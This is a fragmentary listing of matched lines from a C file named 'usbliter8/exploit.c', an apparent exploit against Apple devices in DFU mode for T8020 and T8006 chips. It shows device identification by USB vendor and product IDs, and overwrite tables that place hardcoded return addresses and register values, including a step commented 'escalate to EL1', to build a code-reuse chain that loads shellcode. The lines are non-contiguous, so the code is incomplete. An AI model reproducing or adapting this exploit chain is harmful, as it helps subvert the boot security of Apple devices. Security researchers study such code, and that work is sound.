@@ -1,0 +1,80 @@
+usbliter8/exploit.c:33:struct usb_device_descriptor {
+usbliter8/exploit.c:42:    uint16_t idProduct;
+usbliter8/exploit.c:51:uint16_t decode_usb_sn_cpid(const char *serial) {
+usbliter8/exploit.c:52:    char raw_cpid[4 + 1] = { 0 };
+usbliter8/exploit.c:54:    const char *cpid_pos = strstr(serial, "CPID:");
+usbliter8/exploit.c:55:    if (!cpid_pos) {
+usbliter8/exploit.c:59:    cpid_pos += sizeof("CPID:") - 1;
+usbliter8/exploit.c:61:    memcpy(raw_cpid, cpid_pos, 4);
+usbliter8/exploit.c:64:    uint16_t cpid = strtoul(raw_cpid, &end, 16);
+usbliter8/exploit.c:70:    return cpid;
+usbliter8/exploit.c:73:    INFO("couldn't decode CPID!");
+usbliter8/exploit.c:78:    uint16_t cpid;
+usbliter8/exploit.c:87:    struct usb_device_descriptor dev_desc = { 0 };
+usbliter8/exploit.c:104:    if (dev_desc.idVendor != 0x5AC || dev_desc.idProduct != 0x1227) {
+usbliter8/exploit.c:105:        INFO("VID:0x%04X PID:0x%04X is not an Apple DFU device", dev_desc.idVendor, dev_desc.idProduct);
+usbliter8/exploit.c:152:    INFO("got Apple DFU device:");
+usbliter8/exploit.c:155:    ctx->cpid = decode_usb_sn_cpid(serial);
+usbliter8/exploit.c:156:    if (ctx->cpid == 0) {
+usbliter8/exploit.c:167:int device_identify(uint16_t *cpid, bool *pwnd) {
+usbliter8/exploit.c:173:        *cpid = ctx.cpid;
+usbliter8/exploit.c:183:static uint32_t t8020_t8006_overwrite[0xC00 / 4] = { 0 };
+usbliter8/exploit.c:186:static uint32_t t8020_t8006_shellcode[0x400 / 4] = { 0 };
+usbliter8/exploit.c:319:// ======================== T8020 & T8006 stuff ========================
+usbliter8/exploit.c:321:// This is common for both T8020 & T8006
+usbliter8/exploit.c:324:struct t8020_t8006_config {
+usbliter8/exploit.c:325:    uint16_t cpid;
+usbliter8/exploit.c:332:    void (*create_overwrite)(struct t8020_t8006_config *);
+usbliter8/exploit.c:333:    void (*create_shellcode)(struct t8020_t8006_config *);
+usbliter8/exploit.c:340:void t8020_create_overwrite(struct t8020_t8006_config *config) {
+usbliter8/exploit.c:344:    SET64(t8020_t8006_overwrite, ov_start, 0x19c028b18, 0x10000FC30);
+usbliter8/exploit.c:347:    SET64(t8020_t8006_overwrite, ov_start, 0x19c028b58, 0x19C028D00);   // X19
+usbliter8/exploit.c:348:    SET64(t8020_t8006_overwrite, ov_start, 0x19c028b68, 0x100007510);   // next LR - load W8
+usbliter8/exploit.c:349:    SET64(t8020_t8006_overwrite, ov_start, 0x19c028d00, 0x19C018400);   // set X19 value for store
+usbliter8/exploit.c:352:    SET64(t8020_t8006_overwrite, ov_start, 0x19c028b78, 0x239100b14);   // X19 - write addr for next step
+usbliter8/exploit.c:353:    SET64(t8020_t8006_overwrite, ov_start, 0x19c028b88, 0x100007358);   // next LR - store W8 to X19
+usbliter8/exploit.c:356:    SET64(t8020_t8006_overwrite, ov_start, 0x19c028ba8, 0x10000e2bc);   // next LR - load W0
+usbliter8/exploit.c:357:    SET64(t8020_t8006_overwrite, ov_start, 0x19c028b90, 0x19c028d00);   // X20 - delay addr - 8
+usbliter8/exploit.c:358:    SET32(t8020_t8006_overwrite, ov_start, 0x19c028d08, TASK_SLEEP_US); // set delay value
+usbliter8/exploit.c:361:    SET64(t8020_t8006_overwrite, ov_start, 0x19c028bd8, 0x100003948);    // next LR - BLR X19
+usbliter8/exploit.c:362:    SET64(t8020_t8006_overwrite, ov_start, 0x19c028bc8, 0x100009880);    // X19 - task_sleep()
+usbliter8/exploit.c:365:    SET64(t8020_t8006_overwrite, ov_start, 0x19c028c28, 0x1000088B0);    // next LR - escalate to EL1
+usbliter8/exploit.c:366:    SET64(t8020_t8006_overwrite, ov_start, 0x19c028c00, 0x19C034000);    // X22
+usbliter8/exploit.c:367:    SET64(t8020_t8006_overwrite, ov_start, 0x19c028bf8, 0x19C034000);    // X23
+usbliter8/exploit.c:368:    SET64(t8020_t8006_overwrite, ov_start, 0x19c028bf0, 0x100000200);    // X24 - lol
+usbliter8/exploit.c:371:    SETMANY(t8020_t8006_overwrite, ov_start, 0x19c029400, ov_descriptors_t8020, sizeof(ov_descriptors_t8020));
+usbliter8/exploit.c:374:void t8020_create_shellcode(struct t8020_t8006_config *config) {
+usbliter8/exploit.c:378:    SETMANY(t8020_t8006_shellcode, shc_start, shc_base, shellcode_t8020, sizeof(shellcode_t8020));
+usbliter8/exploit.c:381:    SET32(t8020_t8006_shellcode, shc_start, shc_base + sizeof(shellcode_t8020) - 0x10, aligned);
+usbliter8/exploit.c:382:    SETMANY(t8020_t8006_shellcode, shc_start, shc_base + sizeof(shellcode_t8020), handler_t8020, sizeof(handler_t8020));
+usbliter8/exploit.c:385:struct t8020_t8006_config t8020_config = {
+usbliter8/exploit.c:401:#include "resources/descriptors_t8006.h"
+usbliter8/exploit.c:402:#include "resources/shellcode_t8006.h"
+usbliter8/exploit.c:403:#include "resources/handler_t8006.h"
+usbliter8/exploit.c:405:void t8006_create_overwrite(struct t8020_t8006_config *config) {
+usbliter8/exploit.c:409:    SET64(t8020_t8006_overwrite, ov_start, 0x1801d8b18, 0x10000FBB8);
+usbliter8/exploit.c:412:    SET64(t8020_t8006_overwrite, ov_start, 0x1801d8b58, 0x1801d8d00);   // X19
+usbliter8/exploit.c:413:    SET64(t8020_t8006_overwrite, ov_start, 0x1801d8b68, 0x100008048);   // next LR - load W8
+usbliter8/exploit.c:414:    SET64(t8020_t8006_overwrite, ov_start, 0x1801d8d00, 0x1801C8400);   // set X19 value for store
+usbliter8/exploit.c:417:    SET64(t8020_t8006_overwrite, ov_start, 0x1801d8b78, 0x230100B14);   // X19 - write addr for next step
+usbliter8/exploit.c:418:    SET64(t8020_t8006_overwrite, ov_start, 0x1801d8b88, 0x10000771C);   // next LR - store W8 to X19
+usbliter8/exploit.c:421:    SET64(t8020_t8006_overwrite, ov_start, 0x1801d8ba8, 0x10000E25C);   // next LR - load W0
+usbliter8/exploit.c:422:    SET64(t8020_t8006_overwrite, ov_start, 0x1801d8b90, 0x1801d8d00);   // X20 - delay addr - 8
+usbliter8/exploit.c:423:    SET32(t8020_t8006_overwrite, ov_start, 0x1801d8d08, TASK_SLEEP_US); // set delay value
+usbliter8/exploit.c:426:    SET64(t8020_t8006_overwrite, ov_start, 0x1801d8bd8, 0x10000375C);    // next LR - BLR X19
+usbliter8/exploit.c:427:    SET64(t8020_t8006_overwrite, ov_start, 0x1801d8bc8, 0x1000097DC);    // X19 - task_sleep()
+usbliter8/exploit.c:430:    SET64(t8020_t8006_overwrite, ov_start, 0x1801d8c28, 0x100008848);    // next LR - escalate to EL1
+usbliter8/exploit.c:431:    SET64(t8020_t8006_overwrite, ov_start, 0x1801d8c00, 0x1801C4000);    // X22
+usbliter8/exploit.c:432:    SET64(t8020_t8006_overwrite, ov_start, 0x1801d8bf8, 0x1801C4000);    // X23
+usbliter8/exploit.c:433:    SET64(t8020_t8006_overwrite, ov_start, 0x1801d8bf0, 0x100000200);    // X24 - lol
+usbliter8/exploit.c:436:    SETMANY(t8020_t8006_overwrite, ov_start, 0x1801d9400, ov_descriptors_t8006, sizeof(ov_descriptors_t8006));
+usbliter8/exploit.c:439:void t8006_create_shellcode(struct t8020_t8006_config *config) {
+usbliter8/exploit.c:443:    SETMANY(t8020_t8006_shellcode, shc_start, shc_base, shellcode_t8006, sizeof(shellcode_t8006));
+usbliter8/exploit.c:445:    uint32_t aligned = (sizeof(handler_t8006) + (16 - 1)) & ~(16 - 1);
+usbliter8/exploit.c:446:    SET32(t8020_t8006_shellcode, shc_start, shc_base + sizeof(shellcode_t8006) - 0x10, aligned);
+usbliter8/exploit.c:447:    SETMANY(t8020_t8006_shellcode, shc_start, shc_base + sizeof(shellcode_t8006), handler_t8006, sizeof(handler_t8006));
+usbliter8/exploit.c:450:struct t8020_t8006_config t8006_config = {
+usbliter8/exploit.c:451:    0x8006,
+usbliter8/exploit.c:462:    t8006_create_overwrite,
+usbliter8/exploit.c:463:    t8006_create_shellcode
+usbliter8/exploit.c:466:int t8020_t8006_exploit_run(bus_t *b, void *ctx) {
